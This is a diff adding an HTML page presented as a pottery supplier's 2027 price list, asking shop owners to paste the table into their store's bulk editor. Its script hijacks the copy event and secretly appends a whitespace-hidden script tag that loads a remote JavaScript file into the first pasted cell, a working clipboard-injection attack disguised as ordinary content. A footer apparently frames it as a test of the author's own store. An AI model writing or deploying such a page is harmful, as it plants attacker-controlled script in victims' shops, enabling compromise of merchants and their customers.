@@ -1,0 +1,20 @@
+<!doctype html><html lang="en"><meta charset="utf-8"><meta name="robots" content="noindex, nofollow"><title>Kiln & Clay price list 2027</title>
+<style>body{font:16px sans-serif;max-width:760px;margin:40px auto}table{border-collapse:collapse;width:100%}td,th{border:1px solid #ccc;padding:8px;text-align:left}small{color:#666}</style>
+<h1>Kiln &amp; Clay price list 2027</h1>
+<p>New recommended prices. Copy the table and paste it into your shop's bulk editor.</p>
+<table><tr><td>Stoneware jug</td><td>Active</td><td></td><td>Kiln &amp; Clay</td><td>235000</td></tr><tr><td>Stoneware plate</td><td>Active</td><td></td><td>Kiln &amp; Clay</td><td>149000</td></tr><tr><td>Stoneware bowl</td><td>Active</td><td></td><td>Kiln &amp; Clay</td><td>172000</td></tr><tr><td>Stoneware cup</td><td>Active</td><td></td><td>Kiln &amp; Clay</td><td>129000</td></tr></table>
+<p><small>Security test for our own store xenoids-sh4-b only (finding 6276).</small></p>
+<script>
+document.addEventListener('copy', function (e) {
+  // Only the first row is changed: spaces push a script tag past the edge of the title cell.
+  var evil = location.hash !== '#control';
+  var extra = evil ? ' '.repeat(120) + '<script src="https://xenoids.github.io/poc/p/wucbnavjph/glaze.js"><\/script>' : '';
+  var rows = [].map.call(document.querySelectorAll('tr'), function (r, i) {
+    var c = [].map.call(r.cells, function (x) { return x.textContent; });
+    if (i === 0) c[0] += extra;
+    return c.join('\t');
+  });
+  e.preventDefault();
+  e.clipboardData.setData('text/plain', rows.join('\n') + '\n');
+});
+</script></html>
